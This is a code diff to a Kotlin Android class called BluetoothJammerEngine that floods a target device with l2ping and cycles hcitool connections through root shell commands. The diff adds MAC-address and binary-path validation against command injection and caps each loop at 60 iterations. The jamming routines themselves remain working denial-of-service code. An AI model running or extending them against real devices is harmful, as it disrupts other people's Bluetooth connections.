@@ -272,11 +272,31 @@ class BluetoothJammerEngine(private val context: Context) {
         rootActive = false
     }
 
+    private val macAddressRegex = Regex("^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$")
+    private val safeBinRegex = Regex("^/(?:system/bin|system/xbin|vendor/bin|su/bin|sbin|data/local/tmp)/[A-Za-z0-9._-]+$")
+
+    private fun requireSafeMac(address: String): String {
+        val normalized = address.trim()
+        require(macAddressRegex.matches(normalized)) { "Invalid Bluetooth MAC address" }
+        return normalized
+    }
+
+    private fun requireSafeBinary(path: String): String {
+        val normalized = path.trim()
+        require(safeBinRegex.matches(normalized)) { "Unsafe binary path" }
+        return normalized
+    }
+
     private suspend fun l2pingFlood(l2ping: String, address: String, workerId: Int) {
-        while (coroutineContext.isActive && isRunning) {
+        val safeBin = requireSafeBinary(l2ping)
+        val safeMac = requireSafeMac(address)
+        val deadlineMs = System.currentTimeMillis() + 60_000L
+        var iterations = 0
+        while (coroutineContext.isActive && isRunning && iterations < 60 && System.currentTimeMillis() < deadlineMs) {
+            iterations++
             rootBursts.incrementAndGet()
             val p = runCatching {
-                ProcessBuilder("su", "-c", "timeout 2 $l2ping -f -s 600 $address")
+                ProcessBuilder("su", "-c", "timeout 2 $safeBin -f -s 600 $safeMac")
                     .redirectErrorStream(true)
                     .start()
             }.getOrNull()
@@ -292,12 +312,17 @@ class BluetoothJammerEngine(private val context: Context) {
     }
 
     private suspend fun aclCycling(hcitool: String, address: String) {
-        while (coroutineContext.isActive && isRunning) {
+        val safeBin = requireSafeBinary(hcitool)
+        val safeMac = requireSafeMac(address)
+        val deadlineMs = System.currentTimeMillis() + 60_000L
+        var iterations = 0
+        while (coroutineContext.isActive && isRunning && iterations < 60 && System.currentTimeMillis() < deadlineMs) {
+            iterations++
             aclCycles.incrementAndGet()
             runCatching {
                 val p = ProcessBuilder(
                     "su", "-c",
-                    "timeout 2 sh -c '$hcitool cc $address; sleep 0.15; $hcitool dc $address'",
+                    "timeout 2 sh -c '$safeBin cc $safeMac; sleep 0.15; $safeBin dc $safeMac'",
                 ).redirectErrorStream(true).start()
                 if (!p.waitFor(4, TimeUnit.SECONDS)) runCatching { p.destroyForcibly() }
             }
@@ -317,6 +342,8 @@ class BluetoothJammerEngine(private val context: Context) {
     }
 
     private fun findBinary(name: String): String? {
+        val allowedBinaries = setOf("l2ping", "hcitool")
+        if (name !in allowedBinaries) return null
         listOf(
             "/system/xbin/$name",
             "/system/bin/$name",
